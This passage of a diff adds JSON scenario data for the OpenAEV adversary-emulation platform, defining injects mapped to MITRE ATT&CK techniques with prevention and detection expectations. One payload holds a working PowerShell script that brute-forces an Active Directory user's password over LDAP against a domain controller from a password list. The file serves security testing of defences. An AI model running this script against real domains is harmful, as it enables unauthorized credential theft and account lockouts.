+        "attack_pattern_id" : "ce48bc8f-d59a-4cb3-b821-1b26c36c1daf",
+        "attack_pattern_name" : "Local Accounts",
+        "attack_pattern_description" : "Adversaries may obtain and abuse credentials of a local account as a means of gaining Initial Access, Persistence, Privilege Escalation, or Defense Evasion. Local accounts are those configured by an organization for use by users, remote support, services, or for administration on a single system or service.\n\nLocal Accounts may also be abused to elevate privileges and harvest credentials through [OS Credential Dumping](https://attack.mitre.org/techniques/T1003). Password reuse may allow the abuse of local accounts across a set of machines on a network for the purposes of Privilege Escalation and Lateral Movement. ",
+        "attack_pattern_external_id" : "T1078.003",
+        "attack_pattern_kill_chain_phases" : [ {
+          "phase_id" : "1d79ea3a-5ee7-4e47-a6aa-372949ab21f3",
+          "phase_external_id" : "TA0001",
+          "phase_stix_id" : "x-mitre-tactic--ffd5bcee-6e16-4dd2-8eca-7b3beedf33ca",
+          "phase_name" : "Initial Access",
+          "phase_shortname" : "initial-access",
+          "phase_kill_chain_name" : "mitre-attack",
+          "phase_description" : "The adversary is trying to get into your network.\n\nInitial Access consists of techniques that use various entry vectors to gain their initial foothold within a network. Techniques used to gain a foothold include targeted spearphishing and exploiting weaknesses on public-facing web servers. Footholds gained through initial access may allow for continued access, like valid accounts and use of external remote services, or may be limited-use due to changing passwords.",
+          "phase_order" : 2
+        }, {
+          "phase_id" : "9758b78f-203e-485a-8230-0dee2d74eb7c",
+          "phase_external_id" : "TA0005",
+          "phase_stix_id" : "x-mitre-tactic--78b23412-0651-46d7-a540-170a1ce8bd5a",
+          "phase_name" : "Stealth",
+          "phase_shortname" : "stealth",
+          "phase_kill_chain_name" : "mitre-attack",
+          "phase_description" : "The adversary is trying to hide and conceal their actions, appearing as normal behavior.\n\nStealth consists of techniques that reduce the likelihood of detection by blending in with legitimate activity or minimizing observable signals. These techniques are characterized by concealment behaviors, such as avoiding, obfuscating, or mimicking normal operations, without modifying security controls or compromising collection and monitoring feeds. The goal is to remain indistinguishable from benign activity while leaving defensive systems intact.",
+          "phase_order" : 0
+        }, {
+          "phase_id" : "c4b5e611-54c6-4473-8b8e-ecb9427bc62a",
+          "phase_external_id" : "TA0004",
+          "phase_stix_id" : "x-mitre-tactic--5e29b093-294e-49e9-a803-dab3d73b77dd",
+          "phase_name" : "Privilege Escalation",
+          "phase_shortname" : "privilege-escalation",
+          "phase_kill_chain_name" : "mitre-attack",
+          "phase_description" : "The adversary is trying to gain higher-level permissions.\n\nPrivilege Escalation consists of techniques that adversaries use to gain higher-level permissions on a system or network. Adversaries can often enter and explore a network with unprivileged access but require elevated permissions to follow through on their objectives. Common approaches are to take advantage of system weaknesses, misconfigurations, and vulnerabilities. Examples of elevated access include: \n\n* SYSTEM/root level\n* local administrator\n* user account with admin-like access \n* user accounts with access to specific system or perform specific function\n\nThese techniques often overlap with Persistence techniques, as OS features that let an adversary persist can execute in an elevated context.  ",
+          "phase_order" : 5
+        }, {
+          "phase_id" : "c8bbeb18-fd36-464e-8538-a3c4d1a0add5",
+          "phase_external_id" : "TA0003",
+          "phase_stix_id" : "x-mitre-tactic--5bc1d813-693e-4823-9961-abf9af4b0e92",
+          "phase_name" : "Persistence",
+          "phase_shortname" : "persistence",
+          "phase_kill_chain_name" : "mitre-attack",
+          "phase_description" : "The adversary is trying to maintain their foothold.\n\nPersistence consists of techniques that adversaries use to keep access to systems across restarts, changed credentials, and other interruptions that could cut off their access. Techniques used for persistence include any access, action, or configuration changes that let them maintain their foothold on systems, such as replacing or hijacking legitimate code or adding startup code. ",
+          "phase_order" : 4
+        } ]
+      } ],
+      "injector_contract_domains" : [ "994a38b8-0a97-425c-81c4-ed0923494161" ],
+      "injector_contract_vulnerabilities" : [ ],
+      "injector_contract_atomic_testing" : true,
+      "injector_contract_import_available" : false,
+      "injector_contract_id" : "6cb08b5b-ff19-4327-a79e-e8ed31534b79",
+      "injector_contract_arch" : "ALL_ARCHITECTURES",
+      "injector_contract_injector_type" : "openaev_implant",
+      "injector_contract_payload_status" : "UNVERIFIED",
+      "injector_contract_injectors" : [ "49229430-b5b5-431f-ba5b-f36f599b0144" ],
+      "injector_contract_injector_names" : {
+        "49229430-b5b5-431f-ba5b-f36f599b0144" : "OpenAEV Implant"
+      }
+    },
+    "inject_tags" : [ ],
+    "inject_teams" : [ ],
+    "inject_documents" : [ ]
+  }, {
+    "inject_id" : "942afb6c-17c2-43a5-aecd-17b4f26cce0b",
+    "inject_title" : "Brute Force Credentials of single Active Directory domain user via LDAP against domain controller (NTLM or Kerberos)",
+    "inject_description" : "",
+    "inject_country" : null,
+    "inject_city" : null,
+    "inject_enabled" : true,
+    "inject_content" : {
+      "expectations" : [ {
+        "multiSelectable" : false,
+        "expectation_type" : "PREVENTION",
+        "expectation_name" : "Prevention",
+        "expectation_description" : null,
+        "expectation_score" : 100,
+        "expectation_expectation_group" : false,
+        "expectation_expiration_time" : 21600,
+        "expectation_is_multi_selectable" : false
+      }, {
+        "multiSelectable" : false,
+        "expectation_type" : "DETECTION",
+        "expectation_name" : "Detection",
+        "expectation_description" : null,
+        "expectation_score" : 100,
+        "expectation_expectation_group" : false,
+        "expectation_expiration_time" : 21600,
+        "expectation_is_multi_selectable" : false
+      } ],
+      "obfuscator" : "plain-text",
+      "user" : "$ENV:USERNAME",
+      "passwords_path" : "passwords.txt",
+      "domain" : "$env:UserDnsDomain",
+      "auth" : "NTLM"
+    },
+    "inject_all_teams" : false,
+    "inject_depends_on" : [ ],
+    "inject_depends_duration" : 0,
+    "inject_injector_contract" : {
+      "convertedContent" : {
+        "config" : {
+          "type" : "openaev_implant",
+          "label" : {
+            "en" : "OpenAEV Implant",
+            "fr" : "OpenAEV Implant"
+          },
+          "color_dark" : "#000000",
+          "color_light" : "#000000"
+        },
+        "label" : {
+          "en" : "Brute Force Credentials of single Active Directory domain user via LDAP against domain controller (NTLM or Kerberos)",
+          "fr" : "Brute Force Credentials of single Active Directory domain user via LDAP against domain controller (NTLM or Kerberos)"
+        },
+        "manual" : false,
+        "fields" : [ {
+          "key" : "assets",
+          "label" : "Source assets",
+          "mandatory" : false,
+          "readOnly" : false,
+          "mandatoryGroups" : [ "assets", "asset_groups" ],
+          "mandatoryConditionFields" : null,
+          "mandatoryConditionValues" : null,
+          "visibleConditionFields" : null,
+          "visibleConditionValues" : null,
+          "linkedFields" : [ ],
+          "linkedValues" : [ ],
+          "cardinality" : "n",
+          "defaultValue" : [ ],
+          "type" : "asset"
+        }, {
+          "key" : "asset_groups",
+          "label" : "Source asset groups",
+          "mandatory" : false,
+          "readOnly" : false,
+          "mandatoryGroups" : [ "assets", "asset_groups" ],
+          "mandatoryConditionFields" : null,
+          "mandatoryConditionValues" : null,
+          "visibleConditionFields" : null,
+          "visibleConditionValues" : null,
+          "linkedFields" : [ ],
+          "linkedValues" : [ ],
+          "cardinality" : "n",
+          "defaultValue" : [ ],
+          "type" : "asset-group"
+        }, {
+          "key" : "obfuscator",
+          "label" : "Obfuscators",
+          "mandatory" : false,
+          "readOnly" : false,
+          "mandatoryGroups" : null,
+          "mandatoryConditionFields" : null,
+          "mandatoryConditionValues" : null,
+          "visibleConditionFields" : null,
+          "visibleConditionValues" : null,
+          "linkedFields" : [ ],
+          "linkedValues" : [ ],
+          "cardinality" : "1",
+          "defaultValue" : [ "plain-text" ],
+          "choices" : [ {
+            "label" : "plain-text",
+            "value" : "plain-text"
+          }, {
+            "label" : "base64",
+            "value" : "base64"
+          } ],
+          "type" : "choice"
+        }, {
+          "key" : "expectations",
+          "label" : "Expectations",
+          "mandatory" : false,
+          "readOnly" : false,
+          "mandatoryGroups" : null,
+          "mandatoryConditionFields" : null,
+          "mandatoryConditionValues" : null,
+          "visibleConditionFields" : null,
+          "visibleConditionValues" : null,
+          "linkedFields" : [ ],
+          "linkedValues" : [ ],
+          "cardinality" : "n",
+          "defaultValue" : [ ],
+          "predefinedExpectations" : [ {
+            "multiSelectable" : false,
+            "expectation_type" : "PREVENTION",
+            "expectation_name" : "Prevention",
+            "expectation_description" : null,
+            "expectation_score" : 100.0,
+            "expectation_expectation_group" : false,
+            "expectation_expiration_time" : 21600,
+            "expectation_is_multi_selectable" : false
+          }, {
+            "multiSelectable" : false,
+            "expectation_type" : "DETECTION",
+            "expectation_name" : "Detection",
+            "expectation_description" : null,
+            "expectation_score" : 100.0,
+            "expectation_expectation_group" : false,
+            "expectation_expiration_time" : 21600,
+            "expectation_is_multi_selectable" : false
+          } ],
+          "availableExpectations" : [ {
+            "multiSelectable" : false,
+            "expectation_type" : "DETECTION",
+            "expectation_name" : "Detection",
+            "expectation_description" : null,
+            "expectation_score" : 100.0,
+            "expectation_expectation_group" : false,
+            "expectation_expiration_time" : 21600,
+            "expectation_is_multi_selectable" : false
+          }, {
+            "multiSelectable" : false,
+            "expectation_type" : "PREVENTION",
+            "expectation_name" : "Prevention",
+            "expectation_description" : null,
+            "expectation_score" : 100.0,
+            "expectation_expectation_group" : false,
+            "expectation_expiration_time" : 21600,
+            "expectation_is_multi_selectable" : false
+          }, {
+            "multiSelectable" : false,
+            "expectation_type" : "VULNERABILITY",
+            "expectation_name" : "Vulnerability",
+            "expectation_description" : null,
+            "expectation_score" : 100.0,
+            "expectation_expectation_group" : false,
+            "expectation_expiration_time" : 21600,
+            "expectation_is_multi_selectable" : false
+          } ],
+          "type" : "expectation"
+        }, {
+          "key" : "user",
+          "label" : "user",
+          "mandatory" : true,
+          "readOnly" : false,
+          "mandatoryGroups" : null,
+          "mandatoryConditionFields" : null,
+          "mandatoryConditionValues" : null,
+          "visibleConditionFields" : null,
+          "visibleConditionValues" : null,
+          "linkedFields" : [ ],
+          "linkedValues" : [ ],
+          "defaultValue" : "$ENV:USERNAME",
+          "type" : "text"
+        }, {
+          "key" : "passwords_path",
+          "label" : "passwords_path",
+          "mandatory" : true,
+          "readOnly" : false,
+          "mandatoryGroups" : null,
+          "mandatoryConditionFields" : null,
+          "mandatoryConditionValues" : null,
+          "visibleConditionFields" : null,
+          "visibleConditionValues" : null,
+          "linkedFields" : [ ],
+          "linkedValues" : [ ],
+          "defaultValue" : "PathToAtomicsFolder\\T1110.001\\src\\passwords.txt",
+          "type" : "text"
+        }, {
+          "key" : "domain",
+          "label" : "domain",
+          "mandatory" : true,
+          "readOnly" : false,
+          "mandatoryGroups" : null,
+          "mandatoryConditionFields" : null,
+          "mandatoryConditionValues" : null,
+          "visibleConditionFields" : null,
+          "visibleConditionValues" : null,
+          "linkedFields" : [ ],
+          "linkedValues" : [ ],
+          "defaultValue" : "$env:UserDnsDomain",
+          "type" : "text"
+        }, {
+          "key" : "auth",
+          "label" : "auth",
+          "mandatory" : true,
+          "readOnly" : false,
+          "mandatoryGroups" : null,
+          "mandatoryConditionFields" : null,
+          "mandatoryConditionValues" : null,
+          "visibleConditionFields" : null,
+          "visibleConditionValues" : null,
+          "linkedFields" : [ ],
+          "linkedValues" : [ ],
+          "defaultValue" : "NTLM",
+          "type" : "text"
+        } ],
+        "variables" : [ {
+          "key" : "user",
+          "label" : "User that will receive the injection",
+          "type" : "String",
+          "cardinality" : "1",
+          "children" : [ {
+            "key" : "user.id",
+            "label" : "Id of the user in the platform",
+            "type" : "String",
+            "cardinality" : "1",
+            "children" : [ ]
+          }, {
+            "key" : "user.email",
+            "label" : "Email of the user",
+            "type" : "String",
+            "cardinality" : "1",
+            "children" : [ ]
+          }, {
+            "key" : "user.firstname",
+            "label" : "First name of the user",
+            "type" : "String",
+            "cardinality" : "1",
+            "children" : [ ]
+          }, {
+            "key" : "user.lastname",
+            "label" : "Last name of the user",
+            "type" : "String",
+            "cardinality" : "1",
+            "children" : [ ]
+          }, {
+            "key" : "user.lang",
+            "label" : "Language of the user",
+            "type" : "String",
+            "cardinality" : "1",
+            "children" : [ ]
+          } ]
+        }, {
+          "key" : "exercise",
+          "label" : "Exercise of the current injection",
+          "type" : "Object",
+          "cardinality" : "1",
+          "children" : [ {
+            "key" : "exercise.id",
+            "label" : "Id of the exercise in the platform",
+            "type" : "String",
+            "cardinality" : "1",
+            "children" : [ ]
+          }, {
+            "key" : "exercise.name",
+            "label" : "Name of the exercise",
+            "type" : "String",
+            "cardinality" : "1",
+            "children" : [ ]
+          }, {
+            "key" : "exercise.description",
+            "label" : "Description of the exercise",
+            "type" : "String",
+            "cardinality" : "1",
+            "children" : [ ]
+          } ]
+        }, {
+          "key" : "teams",
+          "label" : "List of team names for the injection",
+          "type" : "String",
+          "cardinality" : "n",
+          "children" : [ ]
+        }, {
+          "key" : "player_uri",
+          "label" : "Player interface platform link",
+          "type" : "String",
+          "cardinality" : "1",
+          "children" : [ ]
+        }, {
+          "key" : "challenges_uri",
+          "label" : "Challenges interface platform link",
+          "type" : "String",
+          "cardinality" : "1",
+          "children" : [ ]
+        }, {
+          "key" : "scoreboard_uri",
+          "label" : "Scoreboard interface platform link",
+          "type" : "String",
+          "cardinality" : "1",
+          "children" : [ ]
+        }, {
+          "key" : "lessons_uri",
+          "label" : "Lessons learned interface platform link",
+          "type" : "String",
+          "cardinality" : "1",
+          "children" : [ ]
+        } ],
+        "context" : { },
+        "atomicTesting" : true,
+        "contract_id" : "2567a36f-53ac-4808-b874-cac918439c98",
+        "contract_attack_patterns_external_ids" : [ ],
+        "is_atomic_testing" : true,
+        "needs_executor" : true,
+        "platforms" : [ "Windows" ],
+        "domains" : [ {
+          "listened" : true,
+          "domain_id" : "994a38b8-0a97-425c-81c4-ed0923494161",
+          "domain_name" : "Endpoint",
+          "domain_color" : "#389CFF",
+          "domain_created_at" : "2026-07-13T17:17:13.795716Z",
+          "domain_updated_at" : "2026-07-13T17:17:13.795716Z"
+        } ]
+      },
+      "listened" : true,
+      "injector_contract_external_id" : null,
+      "injector_contract_labels" : {
+        "en" : "Brute Force Credentials of single Active Directory domain user via LDAP against domain controller (NTLM or Kerberos)",
+        "fr" : "Brute Force Credentials of single Active Directory domain user via LDAP against domain controller (NTLM or Kerberos)"
+      },
+      "injector_contract_manual" : false,
+      "injector_contract_content" : "{\"config\":{\"type\":\"openaev_implant\",\"label\":{\"en\":\"OpenAEV Implant\",\"fr\":\"OpenAEV Implant\"},\"color_dark\":\"#000000\",\"color_light\":\"#000000\"},\"label\":{\"en\":\"Brute Force Credentials of single Active Directory domain user via LDAP against domain controller (NTLM or Kerberos)\",\"fr\":\"Brute Force Credentials of single Active Directory domain user via LDAP against domain controller (NTLM or Kerberos)\"},\"manual\":false,\"fields\":[{\"key\":\"assets\",\"label\":\"Source assets\",\"mandatory\":false,\"readOnly\":false,\"mandatoryGroups\":[\"assets\",\"asset_groups\"],\"mandatoryConditionFields\":null,\"mandatoryConditionValues\":null,\"visibleConditionFields\":null,\"visibleConditionValues\":null,\"linkedFields\":[],\"linkedValues\":[],\"cardinality\":\"n\",\"defaultValue\":[],\"type\":\"asset\"},{\"key\":\"asset_groups\",\"label\":\"Source asset groups\",\"mandatory\":false,\"readOnly\":false,\"mandatoryGroups\":[\"assets\",\"asset_groups\"],\"mandatoryConditionFields\":null,\"mandatoryConditionValues\":null,\"visibleConditionFields\":null,\"visibleConditionValues\":null,\"linkedFields\":[],\"linkedValues\":[],\"cardinality\":\"n\",\"defaultValue\":[],\"type\":\"asset-group\"},{\"key\":\"obfuscator\",\"label\":\"Obfuscators\",\"mandatory\":false,\"readOnly\":false,\"mandatoryGroups\":null,\"mandatoryConditionFields\":null,\"mandatoryConditionValues\":null,\"visibleConditionFields\":null,\"visibleConditionValues\":null,\"linkedFields\":[],\"linkedValues\":[],\"cardinality\":\"1\",\"defaultValue\":[\"plain-text\"],\"choices\":[{\"label\":\"plain-text\",\"value\":\"plain-text\"},{\"label\":\"base64\",\"value\":\"base64\"}],\"type\":\"choice\"},{\"key\":\"expectations\",\"label\":\"Expectations\",\"mandatory\":false,\"readOnly\":false,\"mandatoryGroups\":null,\"mandatoryConditionFields\":null,\"mandatoryConditionValues\":null,\"visibleConditionFields\":null,\"visibleConditionValues\":null,\"linkedFields\":[],\"linkedValues\":[],\"cardinality\":\"n\",\"defaultValue\":[],\"predefinedExpectations\":[{\"multiSelectable\":false,\"expectation_type\":\"PREVENTION\",\"expectation_name\":\"Prevention\",\"expectation_description\":null,\"expectation_score\":100.0,\"expectation_expectation_group\":false,\"expectation_expiration_time\":21600,\"expectation_is_multi_selectable\":false},{\"multiSelectable\":false,\"expectation_type\":\"DETECTION\",\"expectation_name\":\"Detection\",\"expectation_description\":null,\"expectation_score\":100.0,\"expectation_expectation_group\":false,\"expectation_expiration_time\":21600,\"expectation_is_multi_selectable\":false}],\"availableExpectations\":[{\"multiSelectable\":false,\"expectation_type\":\"DETECTION\",\"expectation_name\":\"Detection\",\"expectation_description\":null,\"expectation_score\":100.0,\"expectation_expectation_group\":false,\"expectation_expiration_time\":21600,\"expectation_is_multi_selectable\":false},{\"multiSelectable\":false,\"expectation_type\":\"PREVENTION\",\"expectation_name\":\"Prevention\",\"expectation_description\":null,\"expectation_score\":100.0,\"expectation_expectation_group\":false,\"expectation_expiration_time\":21600,\"expectation_is_multi_selectable\":false},{\"multiSelectable\":false,\"expectation_type\":\"VULNERABILITY\",\"expectation_name\":\"Vulnerability\",\"expectation_description\":null,\"expectation_score\":100.0,\"expectation_expectation_group\":false,\"expectation_expiration_time\":21600,\"expectation_is_multi_selectable\":false}],\"type\":\"expectation\"},{\"key\":\"user\",\"label\":\"user\",\"mandatory\":true,\"readOnly\":false,\"mandatoryGroups\":null,\"mandatoryConditionFields\":null,\"mandatoryConditionValues\":null,\"visibleConditionFields\":null,\"visibleConditionValues\":null,\"linkedFields\":[],\"linkedValues\":[],\"defaultValue\":\"$ENV:USERNAME\",\"type\":\"text\"},{\"key\":\"passwords_path\",\"label\":\"passwords_path\",\"mandatory\":true,\"readOnly\":false,\"mandatoryGroups\":null,\"mandatoryConditionFields\":null,\"mandatoryConditionValues\":null,\"visibleConditionFields\":null,\"visibleConditionValues\":null,\"linkedFields\":[],\"linkedValues\":[],\"defaultValue\":\"PathToAtomicsFolder\\\\T1110.001\\\\src\\\\passwords.txt\",\"type\":\"text\"},{\"key\":\"domain\",\"label\":\"domain\",\"mandatory\":true,\"readOnly\":false,\"mandatoryGroups\":null,\"mandatoryConditionFields\":null,\"mandatoryConditionValues\":null,\"visibleConditionFields\":null,\"visibleConditionValues\":null,\"linkedFields\":[],\"linkedValues\":[],\"defaultValue\":\"$env:UserDnsDomain\",\"type\":\"text\"},{\"key\":\"auth\",\"label\":\"auth\",\"mandatory\":true,\"readOnly\":false,\"mandatoryGroups\":null,\"mandatoryConditionFields\":null,\"mandatoryConditionValues\":null,\"visibleConditionFields\":null,\"visibleConditionValues\":null,\"linkedFields\":[],\"linkedValues\":[],\"defaultValue\":\"NTLM\",\"type\":\"text\"}],\"variables\":[{\"key\":\"user\",\"label\":\"User that will receive the injection\",\"type\":\"String\",\"cardinality\":\"1\",\"children\":[{\"key\":\"user.id\",\"label\":\"Id of the user in the platform\",\"type\":\"String\",\"cardinality\":\"1\",\"children\":[]},{\"key\":\"user.email\",\"label\":\"Email of the user\",\"type\":\"String\",\"cardinality\":\"1\",\"children\":[]},{\"key\":\"user.firstname\",\"label\":\"First name of the user\",\"type\":\"String\",\"cardinality\":\"1\",\"children\":[]},{\"key\":\"user.lastname\",\"label\":\"Last name of the user\",\"type\":\"String\",\"cardinality\":\"1\",\"children\":[]},{\"key\":\"user.lang\",\"label\":\"Language of the user\",\"type\":\"String\",\"cardinality\":\"1\",\"children\":[]}]},{\"key\":\"exercise\",\"label\":\"Exercise of the current injection\",\"type\":\"Object\",\"cardinality\":\"1\",\"children\":[{\"key\":\"exercise.id\",\"label\":\"Id of the exercise in the platform\",\"type\":\"String\",\"cardinality\":\"1\",\"children\":[]},{\"key\":\"exercise.name\",\"label\":\"Name of the exercise\",\"type\":\"String\",\"cardinality\":\"1\",\"children\":[]},{\"key\":\"exercise.description\",\"label\":\"Description of the exercise\",\"type\":\"String\",\"cardinality\":\"1\",\"children\":[]}]},{\"key\":\"teams\",\"label\":\"List of team names for the injection\",\"type\":\"String\",\"cardinality\":\"n\",\"children\":[]},{\"key\":\"player_uri\",\"label\":\"Player interface platform link\",\"type\":\"String\",\"cardinality\":\"1\",\"children\":[]},{\"key\":\"challenges_uri\",\"label\":\"Challenges interface platform link\",\"type\":\"String\",\"cardinality\":\"1\",\"children\":[]},{\"key\":\"scoreboard_uri\",\"label\":\"Scoreboard interface platform link\",\"type\":\"String\",\"cardinality\":\"1\",\"children\":[]},{\"key\":\"lessons_uri\",\"label\":\"Lessons learned interface platform link\",\"type\":\"String\",\"cardinality\":\"1\",\"children\":[]}],\"context\":{},\"atomicTesting\":true,\"contract_id\":\"2567a36f-53ac-4808-b874-cac918439c98\",\"contract_attack_patterns_external_ids\":[],\"is_atomic_testing\":true,\"needs_executor\":true,\"platforms\":[\"Windows\"],\"domains\":[{\"listened\":true,\"domain_id\":\"994a38b8-0a97-425c-81c4-ed0923494161\",\"domain_name\":\"Endpoint\",\"domain_color\":\"#389CFF\",\"domain_created_at\":\"2026-07-13T17:17:13.795716Z\",\"domain_updated_at\":\"2026-07-13T17:17:13.795716Z\"}]}",
+      "injector_contract_custom" : false,
+      "injector_contract_needs_executor" : true,
+      "injector_contract_platforms" : [ "Windows" ],
+      "injector_contract_tags" : [ "a2ab5716-fcd1-451a-bc6d-6e60f7156172", "321a5ff9-aaf1-4a69-9c74-ee62a279d346", "fd41eeac-4eb0-45ae-b8d1-f3a9c654863d", "f61acdd9-71f5-47b3-a3a0-081e4d9bcc93" ],
+      "injector_contract_payload" : {
+        "listened" : true,
+        "payload_id" : "27e9480d-c96b-4ebc-a1ca-2a3a6c6799e8",
+        "payload_type" : "Command",
+        "payload_name" : "Brute Force Credentials of single Active Directory domain user via LDAP against domain controller (NTLM or Kerberos)",
+        "payload_description" : "Attempt to brute force Active Directory domain user on a domain controller, via LDAP, with NTLM or Kerberos\n",
+        "payload_platforms" : [ "Windows" ],
+        "payload_cleanup_executor" : null,
+        "payload_cleanup_command" : null,
+        "payload_elevation_required" : false,
+        "payload_arguments" : [ {
+          "type" : "text",
+          "subtype" : null,
+          "key" : "user",
+          "default_value" : "$ENV:USERNAME",
+          "description" : null,
+          "separator" : null
+        }, {
+          "type" : "text",
+          "subtype" : null,
+          "key" : "passwords_path",
+          "default_value" : "PathToAtomicsFolder\\T1110.001\\src\\passwords.txt",
+          "description" : null,
+          "separator" : null
+        }, {
+          "type" : "text",
+          "subtype" : null,
+          "key" : "domain",
+          "default_value" : "$env:UserDnsDomain",
+          "description" : null,
+          "separator" : null
+        }, {
+          "type" : "text",
+          "subtype" : null,
+          "key" : "auth",
+          "default_value" : "NTLM",
+          "description" : null,
+          "separator" : null
+        } ],
+        "payload_prerequisites" : [ ],
+        "payload_external_id" : "c2969434-672b-4ec8-8df0-bbb91f40e250",
+        "payload_source" : "COMMUNITY",
+        "payload_expectations" : [ "PREVENTION", "DETECTION" ],
+        "payload_status" : "UNVERIFIED",
+        "payload_execution_arch" : "ALL_ARCHITECTURES",
+        "payload_collector_type" : "openaev_atomic_red_team",
+        "payload_detection_remediations" : [ ],
+        "payload_output_parsers" : [ ],
+        "payload_created_at" : "2026-07-14T03:16:33.192967Z",
+        "payload_updated_at" : "2026-07-14T03:16:33.192970Z",
+        "command_executor" : "psh",
+        "command_content" : "if (\"#{auth}\".ToLower() -NotIn @(\"ntlm\",\"kerberos\")) {\n  Write-Host \"Only 'NTLM' and 'Kerberos' auth methods are supported\"\n  exit 1\n}\n\n[System.Reflection.Assembly]::LoadWithPartialName(\"System.DirectoryServices.Protocols\") | Out-Null\n$di = new-object System.DirectoryServices.Protocols.LdapDirectoryIdentifier(\"#{domain}\",389)\n\n$passwordList = Get-Content -Path \"#{passwords_path}\"\nforeach ($password in $passwordList){\n  $credz = new-object System.Net.NetworkCredential(\"#{user}\", $password, \"#{domain}\")\n  $conn = new-object System.DirectoryServices.Protocols.LdapConnection($di, $credz, [System.DirectoryServices.Protocols.AuthType]::#{auth})\n  try {\n    Write-Host \" [-] Attempting ${password} on account #{user}.\"\n    $conn.bind()\n    # if credentials aren't correct, it will break just above and goes into catch block, so if we're here we can display success\n    Write-Host \" [!] #{user}:${password} are valid credentials!\"\n  } catch {\n    Write-Host $_.Exception.Message\n  }\n}\nWrite-Host \"End of bruteforce\"\n"
+      },
+      "injector_contract_created_at" : "2026-07-14T03:16:33.193575Z",
+      "injector_contract_updated_at" : "2026-07-15T07:54:27.662649Z",
+      "injector_contract_attack_patterns" : [ {
+        "attack_pattern_id" : "71ef3eca-1361-43e0-94db-f2cf512a4a00",
+        "attack_pattern_name" : "Password Guessing",
+        "attack_pattern_description" : "Adversaries with no prior knowledge of legitimate credentials within the system or environment may guess passwords to attempt access to accounts. Without knowledge of the password for an account, an adversary may opt to systematically guess the password using a repetitive or iterative mechanism. An adversary may guess login credentials without prior knowledge of system or environment passwords during an operation by using a list of common passwords. Password guessing may or may not take into account the target's policies on password complexity or use policies that may lock accounts out after a number of failed attempts.\n\nGuessing passwords can be a risky option because it could cause numerous authentication failures and account lockouts, depending on the organization's login failure policies. (Citation: Cylance Cleaver)\n\nTypically, management services over commonly used ports are used when guessing passwords. Commonly targeted services include the following:\n\n* SSH (22/TCP)\n* Telnet (23/TCP)\n* FTP (21/TCP)\n* NetBIOS / SMB / Samba (139/TCP & 445/TCP)\n* LDAP (389/TCP)\n* Kerberos (88/TCP)\n* RDP / Terminal Services (3389/TCP)\n* HTTP/HTTP Management Services (80/TCP & 443/TCP)\n* MSSQL (1433/TCP)\n* Oracle (1521/TCP)\n* MySQL (3306/TCP)\n* VNC (5900/TCP)\n* SNMP (161/UDP and 162/TCP/UDP)\n\nIn addition to management services, adversaries may \"target single sign-on (SSO) and cloud-based applications utilizing federated authentication protocols,\" as well as externally facing email applications, such as Office 365.(Citation: US-CERT TA18-068A 2018). Further, adversaries may abuse network device interfaces (such as `wlanAPI`) to brute force accessible wifi-router(s) via wireless authentication protocols.(Citation: Trend Micro Emotet 2020)\n\nIn default environments, LDAP and Kerberos connection attempts are less likely to trigger events over SMB, which creates Windows \"logon failure\" event ID 4625.",
+        "attack_pattern_external_id" : "T1110.001",
+        "attack_pattern_kill_chain_phases" : [ {
+          "phase_id" : "4a8065d0-8dc2-4452-bead-0ca098ddcc2b",
+          "phase_external_id" : "TA0006",
+          "phase_stix_id" : "x-mitre-tactic--2558fd61-8c75-4730-94c4-11926db2a263",
+          "phase_name" : "Credential Access",
+          "phase_shortname" : "credential-access",
+          "phase_kill_chain_name" : "mitre-attack",
+          "phase_description" : "The adversary is trying to steal account names and passwords.\n\nCredential Access consists of techniques for stealing credentials like account names and passwords. Techniques used to get credentials include keylogging or credential dumping. Using legitimate credentials can give adversaries access to systems, make them harder to detect, and provide the opportunity to create more accounts to help achieve their goals.",
+          "phase_order" : 7
+        } ]
+      } ],
+      "injector_contract_domains" : [ "994a38b8-0a97-425c-81c4-ed0923494161" ],
+      "injector_contract_vulnerabilities" : [ ],
+      "injector_contract_atomic_testing" : true,
+      "injector_contract_import_available" : false,
+      "injector_contract_id" : "2567a36f-53ac-4808-b874-cac918439c98",
+      "injector_contract_arch" : "ALL_ARCHITECTURES",
+      "injector_contract_injector_type" : "openaev_implant",
+      "injector_contract_payload_status" : "UNVERIFIED",
+      "injector_contract_injectors" : [ "49229430-b5b5-431f-ba5b-f36f599b0144" ],
+      "injector_contract_injector_names" : {
+        "49229430-b5b5-431f-ba5b-f36f599b0144" : "OpenAEV Implant"
+      }
+    },
+    "inject_tags" : [ ],
+    "inject_teams" : [ ],
+    "inject_documents" : [ ]
+  }, {
+    "inject_id" : "37b60b5c-0054-4979-847d-1d2692239bf9",
+    "inject_title" : "Powershell Cmdlet Scheduled Task",
+    "inject_description" : "",
+    "inject_country" : null,
+    "inject_city" : null,
+    "inject_enabled" : true,
+    "inject_content" : {
+      "expectations" : [ {
+        "multiSelectable" : false,
+        "expectation_type" : "PREVENTION",
+        "expectation_name" : "Prevention",
+        "expectation_description" : null,
+        "expectation_score" : 100,
+        "expectation_expectation_group" : false,
+        "expectation_expiration_time" : 21600,
+        "expectation_is_multi_selectable" : false
+      }, {
+        "multiSelectable" : false,
+        "expectation_type" : "DETECTION",
+        "expectation_name" : "Detection",
+        "expectation_description" : null,
+        "expectation_score" : 100,
+        "expectation_expectation_group" : false,
+        "expectation_expiration_time" : 21600,
+        "expectation_is_multi_selectable" : false
+      } ],
+      "obfuscator" : "plain-text"
+    },
+    "inject_all_teams" : false,
+    "inject_depends_on" : [ ],
+    "inject_depends_duration" : 240,
+    "inject_injector_contract" : {
+      "convertedContent" : {
+        "config" : {
+          "type" : "openaev_implant",
+          "label" : {
+            "en" : "OpenAEV Implant",
+            "fr" : "OpenAEV Implant"
+          },
+          "color_dark" : "#000000",
+          "color_light" : "#000000"
+        },
+        "label" : {
+          "en" : "Powershell Cmdlet Scheduled Task",
+          "fr" : "Powershell Cmdlet Scheduled Task"
+        },
+        "manual" : false,
+        "fields" : [ {
+          "key" : "assets",
+          "label" : "Source assets",
+          "mandatory" : false,
+          "readOnly" : false,
+          "mandatoryGroups" : [ "assets", "asset_groups" ],
+          "mandatoryConditionFields" : null,
+          "mandatoryConditionValues" : null,
+          "visibleConditionFields" : null,
+          "visibleConditionValues" : null,
+          "linkedFields" : [ ],
+          "linkedValues" : [ ],
+          "cardinality" : "n",
+          "defaultValue" : [ ],
+          "type" : "asset"
+        }, {
+          "key" : "asset_groups",
+          "label" : "Source asset groups",
+          "mandatory" : false,
+          "readOnly" : false,
+          "mandatoryGroups" : [ "assets", "asset_groups" ],
+          "mandatoryConditionFields" : null,
+          "mandatoryConditionValues" : null,
+          "visibleConditionFields" : null,
+          "visibleConditionValues" : null,
